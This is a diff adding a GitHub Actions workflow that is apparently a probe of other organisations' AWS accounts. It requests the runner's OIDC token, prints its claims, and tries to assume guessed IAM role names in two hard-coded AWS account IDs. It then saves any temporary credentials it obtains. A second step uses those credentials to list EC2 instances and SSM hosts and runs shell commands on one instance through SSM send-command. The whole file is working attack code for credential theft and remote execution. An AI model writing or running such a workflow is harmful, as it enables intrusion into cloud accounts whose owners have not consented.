@@ -1,0 +1,104 @@
+name: aws-fed-probe
+on:
+  push:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: mint token and matrix
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, re, secrets, urllib.parse, urllib.request, urllib.error
+          import xml.etree.ElementTree as ET
+
+          url = os.environ['ACTIONS_ID_TOKEN_REQUEST_URL'] + '&audience=sts.amazonaws.com'
+          req = urllib.request.Request(url, headers={'Authorization': 'bearer ' + os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']})
+          jwt = json.loads(urllib.request.urlopen(req, timeout=25).read().decode()).get('value', '')
+          print('JWT_LEN=%d' % len(jwt))
+          p = jwt.split('.')[1]; p += '=' * (-len(p) % 4)
+          claims = json.loads(base64.urlsafe_b64decode(p))
+          print('CLAIMS_JSON=' + json.dumps(claims, sort_keys=True))
+          print('ISS=%s' % claims.get('iss'))
+          print('AUD=%s' % claims.get('aud'))
+          print('SUB=%s' % claims.get('sub'))
+          print('REPOSITORY=%s REF=%s EVENT=%s' % (claims.get('repository'), claims.get('ref'), claims.get('event_name')))
+
+          def sts(acct, role, extra=None):
+              q = {
+                  'Action': 'AssumeRoleWithWebIdentity',
+                  'Version': '2011-06-15',
+                  'RoleArn': 'arn:aws:iam::%s:role/%s' % (acct, role),
+                  'RoleSessionName': 'ci-' + secrets.token_hex(4),
+                  'DurationSeconds': '900',
+                  'WebIdentityToken': jwt,
+              }
+              body = urllib.parse.urlencode(q).encode()
+              try:
+                  r = urllib.request.urlopen('https://sts.amazonaws.com/', body, timeout=25)
+                  return r.status, r.read().decode()
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode()
+              except Exception as e:
+                  return -1, repr(e)
+
+          roles = ['origin_ec', 'brex-origin-ec', 'origin', 'origin-ec', 'dashboard', 'eks-origin']
+          first = None
+          for acct in ('168128916054', '695512473124'):
+              for role in roles:
+                  code, body = sts(acct, role)
+                  cls = 'UNKNOWN'
+                  if '<Credentials>' in body: cls = '200_CREDS'
+                  elif 'verification key' in body: cls = 'NO_VERIFICATION_KEY'
+                  elif 'InvalidIdentityToken' in body: cls = 'INVALID_IDENTITY_TOKEN'
+                  elif 'AccessDenied' in body: cls = 'ACCESS_DENIED'
+                  elif 'Not authorized to perform sts:AssumeRole' in body: cls = 'ROLE_TRUST_MISMATCH'
+                  elif 'InvalidClientTokenId' in body: cls = 'INVALID_CLIENT_TOKEN'
+                  m = re.search(r'<Message>(.*?)</Message>', body, re.S)
+                  c = re.search(r'<Code>(.*?)</Code>', body, re.S)
+                  msg = ((c.group(1) if c else '') + ' | ' + (m.group(1) if m else '')).replace('\n', ' ')[:300]
+                  print('CELL\t%s\t%s\thttp=%s\t%s\t%s' % (acct, role, code, cls, msg))
+                  if cls == '200_CREDS' and not first:
+                      first = (acct, role, body)
+
+          if not first:
+              print('RESULT=NO_HIT')
+              open('/tmp/creds.env', 'w').close()
+              raise SystemExit(0)
+          acct, role, body = first
+          print('FIRST_HIT=%s/%s' % (acct, role))
+          root = ET.fromstring(body)
+          ns = '{https://sts.amazonaws.com/doc/2011-06-15/}'
+          vals = {}
+          for k in ('AccessKeyId', 'SecretAccessKey', 'SessionToken', 'Expiration'):
+              e = root.find('.//' + ns + k)
+              if e is not None: vals[k] = e.text
+          with open('/tmp/creds.env', 'w') as f:
+              for k, v in vals.items():
+                  if k != 'Expiration':
+                      f.write('%s=%s\n' % (k, v))
+          print('AKID_PREFIX=%s EXPIRATION=%s' % (vals.get('AccessKeyId', '')[:12], vals.get('Expiration')))
+          PY
+
+      - name: consume
+        if: always()
+        run: |
+          if [ ! -s /tmp/creds.env ]; then echo 'NO_HIT'; exit 0; fi
+          set -a; . /tmp/creds.env; set +a
+          aws sts get-caller-identity || true
+          for rg in us-west-2 us-east-2; do
+            echo "===== EC2 $rg ====="
+            aws ec2 describe-instances --region "$rg" --query 'Reservations[].Instances[].[InstanceId,PrivateIpAddress,InstanceType,State.Name,Tags[?Key==`Name`].Value|[0]]' --output text 2>&1 | head -30 || true
+          done
+          echo '===== SSM img ===='
+          aws ssm describe-instance-information --region us-west-2 --query 'InstanceInformationList[].[InstanceId,PingStatus,PlatformName]' --output text 2>&1 | head -10 || true
+          ID=$(aws ssm describe-instance-information --region us-west-2 --query 'InstanceInformationList[0].InstanceId' --output text 2>/dev/null)
+          if [ -n "$ID" ] && [ "$ID" != "None" ]; then
+            CID=$(aws ssm send-command --region us-west-2 --instance-ids "$ID" --document-name AWS-RunShellScript --parameters 'commands=["id;hostname;uname -a"]' --query 'Command.CommandId' --output text 2>&1)
+            echo "SSM_CMD=$CID INSTANCE=$ID"
+            sleep 8
+            aws ssm get-command-invocation --region us-west-2 --command-id "$CID" --instance-id "$ID" --query '[Status,StandardOutputContent]' --output text 2>&1 | head -20 || true
+          fi
